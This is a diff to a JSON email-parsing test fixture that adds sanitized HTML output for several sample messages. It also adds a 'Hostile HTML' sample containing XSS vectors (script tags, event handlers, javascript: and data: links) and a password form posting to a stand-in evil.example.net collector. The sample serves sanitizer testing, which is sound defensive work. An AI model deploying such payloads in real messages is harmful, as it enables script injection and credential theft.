@@ -74,7 +74,8 @@
             "hasMore": false
         },
         "specialUse": "\\Inbox",
-        "messageSpecialUse": "\\Inbox"
+        "messageSpecialUse": "\\Inbox",
+        "webSafeHtml": "<div style=\"overflow: auto; contain: paint;\"><div><p>See <img src=\"data:image/gif;base64,R0lGODlhAQABAIAAAP///wAAACwAAAAAAQABAAACAkQBADs=\"></p></div></div>"
     },
     "autoreply-rfc3834-01.eml": {
         "path": "INBOX",
@@ -422,7 +423,8 @@
         },
         "isAutoReply": true,
         "specialUse": "\\Inbox",
-        "messageSpecialUse": "\\Inbox"
+        "messageSpecialUse": "\\Inbox",
+        "webSafeHtml": "<div style=\"overflow: auto; contain: paint;\"><div>This email inbox (<a href=\"mailto:kijitora@example.com\" target=\"_blank\" rel=\"noopener noreferrer\">kijitora@example.com</a>) is no longer in use. Please contact someone else at Example or visit https://www.example.com/en/contact for assistance.</div></div>"
     },
     "bounce-delayed.eml": {
         "path": "INBOX",
@@ -1053,7 +1055,8 @@
             "hasMore": false
         },
         "specialUse": "\\Inbox",
-        "messageSpecialUse": "\\Inbox"
+        "messageSpecialUse": "\\Inbox",
+        "webSafeHtml": "<div style=\"overflow: auto; contain: paint;\"><div><span>html sectionÜ</span></div></div>"
     },
     "mailparser-delivery-status.eml": {
         "path": "INBOX",
@@ -1119,7 +1122,8 @@
         "specialUse": "\\Inbox",
         "messageSpecialUse": "\\Inbox",
         "isBounce": true,
-        "relatedMessageId": "<xxxxx@email.amazonses.com>"
+        "relatedMessageId": "<xxxxx@email.amazonses.com>",
+        "webSafeHtml": "<div style=\"overflow: auto; contain: paint;\"><div><div>Hi, <div>&nbsp;</div><div>test email</div></div></div></div>"
     },
     "mailparser-mixed.eml": {
         "path": "INBOX",
@@ -1136,7 +1140,8 @@
             "hasMore": false
         },
         "specialUse": "\\Inbox",
-        "messageSpecialUse": "\\Inbox"
+        "messageSpecialUse": "\\Inbox",
+        "webSafeHtml": "<div style=\"overflow: auto; contain: paint;\"><div><hr> This e-mail message has been scanned for Viruses and Content and cleared <hr></div></div>"
     },
     "mailparser-nested.eml": {
         "path": "INBOX",
@@ -1168,7 +1173,8 @@
             "hasMore": false
         },
         "specialUse": "\\Inbox",
-        "messageSpecialUse": "\\Inbox"
+        "messageSpecialUse": "\\Inbox",
+        "webSafeHtml": "<div style=\"overflow: auto; contain: paint;\"><div><p>Dear Sir</p><p>Good evening.</p><p></p><p>The footer</p></div></div>"
     },
     "no-content-type.eml": {
         "path": "INBOX",
@@ -1210,5 +1216,149 @@
         },
         "specialUse": "\\Inbox",
         "messageSpecialUse": "\\Inbox"
+    },
+    "webhtml-hostile.eml": {
+        "path": "INBOX",
+        "date": "2026-12-01T09:00:00.000Z",
+        "flags": [],
+        "unseen": true,
+        "size": 1054,
+        "subject": "Hostile HTML",
+        "from": {
+            "name": "",
+            "address": "sender@example.com"
+        },
+        "replyTo": [
+            {
+                "name": "",
+                "address": "sender@example.com"
+            }
+        ],
+        "sender": {
+            "name": "",
+            "address": "sender@example.com"
+        },
+        "to": [
+            {
+                "name": "",
+                "address": "rcpt@example.com"
+            }
+        ],
+        "messageId": "<hostile-html@example.com>",
+        "headers": {
+            "from": ["sender@example.com"],
+            "to": ["rcpt@example.com"],
+            "subject": ["Hostile HTML"],
+            "message-id": ["<hostile-html@example.com>"],
+            "mime-version": ["1.0"],
+            "content-type": ["text/html; charset=utf-8"]
+        },
+        "text": {
+            "html": "<html><head><base href=\"https://evil.example.net/\"><meta http-equiv=\"refresh\" content=\"0;url=https://evil.example.net/\"><style>body{background:url(https://evil.example.net/bg.png)} .x{color:red}</style><script>alert(1)</script></head><body onload=\"alert(2)\"><p class=\"x\" onclick=\"alert(3)\" style=\"color:blue;behavior:url(x.htc)\">Click <a href=\"javascript:alert(4)\">here</a> or <a href=\"https://example.com/ok\" target=\"_self\">there</a>.</p><iframe src=\"https://evil.example.net/frame\"></iframe><form action=\"https://evil.example.net/collect\"><input name=\"password\" type=\"password\"><button>Send</button></form><object data=\"https://evil.example.net/x.swf\"></object><svg><script>alert(5)</script><a xlink:href=\"javascript:alert(6)\">svg</a></svg><img src=\"x\" onerror=\"alert(7)\"><a href=\"data:text/html;base64,PHNjcmlwdD5hbGVydCg4KTwvc2NyaXB0Pg==\">data link</a></body></html>",
+            "hasMore": false
+        },
+        "specialUse": "\\Inbox",
+        "messageSpecialUse": "\\Inbox",
+        "webSafeHtml": "<div style=\"overflow: auto; contain: paint;\"><div style=\"background: url(https://evil.example.net/bg.png);\"><p class=\"x\" style=\"color: blue; behavior: url(x.htc);\">Click <a target=\"_blank\" rel=\"noopener noreferrer\">here</a> or <a href=\"https://example.com/ok\" target=\"_blank\" rel=\"noopener noreferrer\">there</a>.</p> Send <img src=\"x\"><a target=\"_blank\" rel=\"noopener noreferrer\">data link</a></div></div>"
+    },
+    "webhtml-images.eml": {
+        "path": "INBOX",
+        "date": "2026-12-01T09:00:00.000Z",
+        "flags": [],
+        "unseen": true,
+        "size": 772,
+        "subject": "Newsletter with images",
+        "from": {
+            "name": "",
+            "address": "news@example.com"
+        },
+        "replyTo": [
+            {
+                "name": "",
+                "address": "news@example.com"
+            }
+        ],
+        "sender": {
+            "name": "",
+            "address": "news@example.com"
+        },
+        "to": [
+            {
+                "name": "",
+                "address": "rcpt@example.com"
+            }
+        ],
+        "attachments": [
+            {
+                "contentType": "image/gif",
+                "size": 36,
+                "embedded": true,
+                "inline": true,
+                "encodedInMessage": false,
+                "contentId": "<inline-logo@example.com>"
+            }
+        ],
+        "messageId": "<webhtml-images@example.com>",
+        "headers": {
+            "from": ["news@example.com"],
+            "to": ["rcpt@example.com"],
+            "subject": ["Newsletter with images"],
+            "message-id": ["<webhtml-images@example.com>"],
+            "mime-version": ["1.0"],
+            "content-type": ["multipart/related; boundary=\"rel\""]
+        },
+        "text": {
+            "html": "<html><body><table width=\"600\"><tr><td><img src=\"https://cdn.example.com/hero.png\" width=\"600\" alt=\"Hero\"><img src=\"https://track.example.com/open?id=1\" width=\"1\" height=\"1\"><img src=\"cid:inline-logo@example.com\" alt=\"Logo\"></td></tr></table><p style=\"font-family:Arial;font-size:14px\">Read <a href=\"https://example.com/article\">the article</a>.</p></body></html>",
+            "hasMore": false
+        },
+        "specialUse": "\\Inbox",
+        "messageSpecialUse": "\\Inbox",
+        "webSafeHtml": "<div style=\"overflow: auto; contain: paint;\"><div><table width=\"600\"><tbody><tr><td><img src=\"https://cdn.example.com/hero.png\" width=\"600\" alt=\"Hero\"><img src=\"https://track.example.com/open?id=1\" width=\"1\" height=\"1\"><img src=\"data:image/gif;base64,R0lGODlhAQABAIAAAP///wAAACwAAAAAAQABAAACAkQBADs=\" alt=\"Logo\"></td></tr></tbody></table><p style=\"font-family:Arial;font-size:14px\">Read <a href=\"https://example.com/article\" target=\"_blank\" rel=\"noopener noreferrer\">the article</a>.</p></div></div>"
+    },
+    "webhtml-quoted-thread.eml": {
+        "path": "INBOX",
+        "date": "2026-12-01T09:00:00.000Z",
+        "flags": [],
+        "unseen": true,
+        "size": 731,
+        "subject": "Re: Lunch",
+        "from": {
+            "name": "Bob",
+            "address": "bob@example.com"
+        },
+        "replyTo": [
+            {
+                "name": "Bob",
+                "address": "bob@example.com"
+            }
+        ],
+        "sender": {
+            "name": "Bob",
+            "address": "bob@example.com"
+        },
+        "to": [
+            {
+                "name": "Alice",
+                "address": "alice@example.com"
+            }
+        ],
+        "messageId": "<webhtml-thread@example.com>",
+        "inReplyTo": "<lunch@example.com>",
+        "headers": {
+            "from": ["Bob <bob@example.com>"],
+            "to": ["Alice <alice@example.com>"],
+            "subject": ["Re: Lunch"],
+            "message-id": ["<webhtml-thread@example.com>"],
+            "in-reply-to": ["<lunch@example.com>"],
+            "mime-version": ["1.0"],
+            "content-type": ["text/html; charset=utf-8"]
+        },
+        "text": {
+            "html": "<html><body><div>Sounds good, see you at noon.</div><br><div class=\"gmail_quote\"><div class=\"gmail_attr\">On Mon, Dec 7, 2026 at 9:00 AM Alice &lt;alice@example.com&gt; wrote:<br></div><blockquote class=\"gmail_quote\" style=\"margin:0 0 0 .8ex;border-left:1px #ccc solid;padding-left:1ex\">Lunch tomorrow? I was thinking of the new place on the corner, the one with the long tables by the window. They open at eleven and get busy after noon, so we should be there early.<br><br>Alice</blockquote></div></body></html>",
+            "hasMore": false
+        },
+        "specialUse": "\\Inbox",
+        "messageSpecialUse": "\\Inbox",
+        "webSafeHtml": "<div style=\"overflow: auto; contain: paint;\"><div><div>Sounds good, see you at noon.</div><br><details class=\"ee-collapsed-thread\"><summary class=\"ee-collapsed-thread-toggle\"></summary><div class=\"gmail_quote\"><div class=\"gmail_attr\">On Mon, Dec 7, 2026 at 9:00 AM Alice &lt;alice@example.com&gt; wrote:<br></div><blockquote class=\"gmail_quote\" style=\"margin:0 0 0 .8ex;border-left:1px #ccc solid;padding-left:1ex\">Lunch tomorrow? I was thinking of the new place on the corner, the one with the long tables by the window. They open at eleven and get busy after noon, so we should be there early.<br><br>Alice</blockquote></div></details></div></div>"
     }
 }
